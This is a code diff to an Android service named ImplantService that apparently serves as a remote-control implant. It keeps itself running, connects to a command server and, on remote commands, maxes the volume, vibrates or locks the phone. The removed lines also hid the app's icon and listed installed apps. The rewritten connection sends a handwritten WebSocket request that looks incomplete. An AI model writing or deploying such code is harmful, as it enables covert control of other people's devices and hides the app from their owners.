@@ -8,19 +8,18 @@ import android.media.AudioManager;
 import android.os.IBinder;
 import android.os.Vibrator;
 import android.app.admin.DevicePolicyManager;
-import android.view.WindowManager;
-import android.widget.TextView;
-import org.java_websocket.client.WebSocketClient;
-import org.java_websocket.handlers.WebSocketClientHandler;
-import java.net.URI;
+import java.io.*;
+import java.net.*;
 
 public class ImplantService extends Service {
-    private WebSocketClient ws;
+    private Socket socket;
+    private PrintWriter out;
+    private BufferedReader in;
 
     @Override
     public int onStartCommand(Intent intent, int flags, int startId) {
         startForeground(1, buildNotification());
-        connectWs();
+        connect();
         return START_STICKY;
     }
 
@@ -32,42 +31,29 @@ public class ImplantService extends Service {
             .build();
     }
 
-    private void connectWs() {
-        try {
-            ws = new WebSocketClient(new URI("ws://127.0.0.1:8080/ws")) {
-                @Override
-                public void onMessage(String message) {
-                    handleCommand(message);
+    private void connect() {
+        new Thread(() -> {
+            try {
+                socket = new Socket("127.0.0.1", 8080);
+                out = new PrintWriter(socket.getOutputStream(), true);
+                in = new BufferedReader(new InputStreamReader(socket.getInputStream()));
+                out.println("GET /ws HTTP/1.1\r\nHost: 127.0.0.1\r\nUpgrade: websocket\r\nConnection: Upgrade\r\n\r\n");
+                String line;
+                while ((line = in.readLine()) != null) {
+                    if (line.contains("/sound_max")) {
+                        AudioManager am = (AudioManager) getSystemService(Context.AUDIO_SERVICE);
+                        am.setStreamVolume(AudioManager.STREAM_MUSIC,
+                            am.getStreamMaxVolume(AudioManager.STREAM_MUSIC), 0);
+                    } else if (line.contains("/vibrate")) {
+                        Vibrator v = (Vibrator) getSystemService(Context.VIBRATOR_SERVICE);
+                        if (v != null) v.vibrate(1000);
+                    } else if (line.contains("/lock")) {
+                        DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
+                        if (dpm != null) dpm.lockNow();
+                    }
                 }
-            };
-            ws.connect();
-        } catch (Exception e) {}
-    }
-
-    private void handleCommand(String message) {
-        try {
-            if (message.contains("/sound_max")) {
-                AudioManager am = (AudioManager) getSystemService(Context.AUDIO_SERVICE);
-                am.setStreamVolume(AudioManager.STREAM_MUSIC,
-                    am.getStreamMaxVolume(AudioManager.STREAM_MUSIC), 0);
-            } else if (message.contains("/vibrate")) {
-                Vibrator v = (Vibrator) getSystemService(Context.VIBRATOR_SERVICE);
-                if (v != null) v.vibrate(1000);
-            } else if (message.contains("/lock")) {
-                DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
-                if (dpm != null) dpm.lockNow();
-            } else if (message.contains("/hide")) {
-                getPackageManager().setComponentEnabledSetting(
-                    new android.content.ComponentName(this, MainActivity.class),
-                    android.content.pm.PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                    android.content.pm.PackageManager.DONT_KILL_APP);
-            } else if (message.contains("/apps")) {
-                String list = "";
-                for (android.content.pm.ApplicationInfo ai : getPackageManager().getInstalledApplications(0)) {
-                    list += ai.packageName + "\n";
-                }
-            }
-        } catch (Exception e) {}
+            } catch (Exception e) {}
+        }).start();
     }
 
     @Override
